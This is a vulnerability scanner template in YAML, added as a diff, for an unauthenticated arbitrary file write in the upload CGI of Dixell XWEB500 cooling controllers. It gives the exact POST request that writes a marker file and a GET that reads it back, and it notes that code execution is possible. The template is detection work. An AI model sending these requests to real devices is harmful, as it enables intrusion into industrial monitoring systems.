@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv4-dixell-logoextra-upload
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: "/cgi-bin/logo_extra_upload.cgi"
+    Headers: "Content-Type: application/octet-stream"
+    PostData: "abszse.txt\r\ndixell-xweb500-filewrite"
+    AdditionalParams: ''
+    Remark: "首行为落盘文件名、其余为写入内容的上传报文"
+    ExecuteCondition: ''
+  - Method: GET
+    Url: "/logo/abszse.txt"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "回取写入的文件验证内容一致"
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: "dixell-xweb500-filewrite"
+    Logic: "and"
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '8.8'
+Fingerprint: ''
+Lang: []
+Tags: [upload, filewrite]
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: "Dixell XWEB500 logo_extra_upload.cgi 任意文件写入"
+    Description: |
+      Dixell XWEB500 制冷监控设备的 /cgi-bin/logo_extra_upload.cgi 上传接口未做鉴权，报文首行直接指定落盘文件名（可写到 /logo/ 目录，配合 .cgi 等扩展名可致代码执行）。
+      判定依据（两步取回验证）：先写入仅含固定标记 dixell-xweb500-filewrite 的文本文件，再 GET /logo/abszse.txt 回取；只有内容原样回读才判定命中，单纯 200 不算，误报率低。
+    Solution: |
+      对上传接口加鉴权；限制落盘目录与扩展名白名单；禁止向 Web 可解析目录写入。
+  en:
+    Name: "Dixell XWEB500 logo_extra_upload.cgi Arbitrary File Write"
+    Description: |
+      The /cgi-bin/logo_extra_upload.cgi upload endpoint of Dixell XWEB500 cooling controllers has no auth; the first body line directly controls the saved filename (writable to /logo/, and scriptable extensions can lead to code execution).
+      Detection (two-step fetch-back): write a text file containing only the marker dixell-xweb500-filewrite, then GET /logo/abszse.txt; a hit requires the exact content to be read back, so false positives are minimal.
+    Solution: |
+      Add authentication to the upload endpoint; restrict destination directories and use extension whitelists.
